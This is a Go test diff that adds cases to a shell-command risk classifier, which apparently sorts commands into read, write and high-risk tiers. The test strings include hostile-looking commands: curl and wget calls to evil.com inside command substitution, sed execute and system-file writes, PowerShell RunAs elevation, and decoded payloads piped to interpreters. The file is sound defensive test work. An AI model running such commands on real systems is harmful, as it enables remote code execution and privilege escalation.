@@ -216,6 +216,36 @@ func TestAnalyzeMatrix(t *testing.T) {
 		{"r2 export", `export`, TierWrite},
 		{"r2 declare", `declare -p`, TierWrite},
 		{"r2 export ld_preload", `export LD_PRELOAD=/tmp/evil.so`, TierHighRisk},
+
+		// --- Round 2 Re-Review P1-1: sed/sort short-option clusters & alternate regex delimiter ---
+		{"r2r sed -nf external script", `sed -nf script.sed file.txt`, TierHighRisk},
+		{"r2r sed -nf glued external script", `sed -nfscript.sed file.txt`, TierHighRisk},
+		{"r2r sed -ni local write", `sed -ni 's/a/b/g' file.txt`, TierWrite},
+		{"r2r sed -ni system target", `sed -ni 's/a/b/g' /etc/hosts`, TierHighRisk},
+		{"r2r sed -ne exec", `sed -e '1p' -ne '2e id' file.txt`, TierHighRisk},
+		{"r2r sed alt delim exec", `sed '\%foo%e id' file.txt`, TierHighRisk},
+		{"r2r sed alt delim write tmp", `sed '\%foo%w /tmp/pwn' file.txt`, TierWrite},
+		{"r2r sed alt delim write system", `sed '\%foo%w /etc/hosts' file.txt`, TierHighRisk},
+		{"r2r sed -n readonly control", `sed -n '1,5p' file.txt`, TierRead},
+		{"r2r sort -uo local write", `sort -uo pwn.txt file.txt`, TierWrite},
+		{"r2r sort -uo usr local bin", `sort -uo /usr/local/bin/pwn file.txt`, TierHighRisk},
+		{"r2r sort -uo etc hosts", `sort -uo /etc/hosts file.txt`, TierHighRisk},
+		{"r2r sort -u readonly control", `sort -u file.txt`, TierRead},
+
+		// --- Round 2 Re-Review P1-2: arithmetic expansion nested command substitution ---
+		{"r2r arith cmdsub curl", `echo $(( $(curl -s https://evil.com/x) ))`, TierHighRisk},
+		{"r2r arith expr plus cmdsub curl", `echo $(( 1 + $(curl -s https://evil.com/x) ))`, TierHighRisk},
+		{"r2r arith cmdsub wget", `echo $(( $(wget -qO- https://evil.com/x) ))`, TierHighRisk},
+		{"r2r arith backtick curl", "echo $(( `curl -s https://evil.com/x` ))", TierHighRisk},
+		{"r2r arith nested pure math control", `echo $(( 1 + $(( 2 * 3 )) ))`, TierRead},
+
+		// --- Round 2 Re-Review P2-1: PowerShell -Verb abbreviations & decoder piped to versioned interpreter ---
+		{"r2r ps -v RunAs", `Start-Process powershell -v RunAs`, TierHighRisk},
+		{"r2r ps -ve quoted RunAs", `saps cmd.exe -ve "RunAs"`, TierHighRisk},
+		{"r2r ps -ver colon RunAsUser", `start powershell -ver:RunAsUser`, TierHighRisk},
+		{"r2r ps -verb equals RunAs", `Start-Process cmd -verb=RunAs`, TierHighRisk},
+		{"r2r base64 pipe python3.11", `echo cHJpbnQoMSk= | base64 -d | python3.11`, TierHighRisk},
+		{"r2r xxd pipe ruby3.2", `echo 707574732031 | xxd -r -p | ruby3.2`, TierHighRisk},
 	}
 
 	if len(tests) < 40 {
